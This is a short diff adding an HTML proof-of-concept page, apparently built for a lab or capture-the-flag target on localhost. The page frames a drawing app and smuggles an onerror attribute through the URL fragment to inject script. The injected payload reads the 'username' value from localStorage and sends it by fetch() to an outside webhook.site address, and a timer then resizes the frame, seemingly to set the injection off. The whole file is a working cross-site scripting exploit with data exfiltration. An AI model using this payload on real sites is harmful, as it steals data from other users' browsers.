@@ -1,0 +1,24 @@
+<!doctype html>
+<html>
+<body>
+<iframe id="i" width="300" height="300"></iframe>
+
+<script>
+const i = document.getElementById("i");
+
+const payload =
+  "fetch('https://78cb92cf-67ee-42e8-bbd4-e4660380e3bc.webhook.site' + encodeURIComponent(localStorage.getItem('username')))";
+
+i.src =
+  "http://localhost:4000/drawing/abcd" +
+  "#src=1&onerror=" +
+  encodeURIComponent(payload) +
+  "&is";
+
+setTimeout(() => {
+  i.width = 1000;
+  i.height = 1000;
+}, 1000);
+</script>
+</body>
+</html>
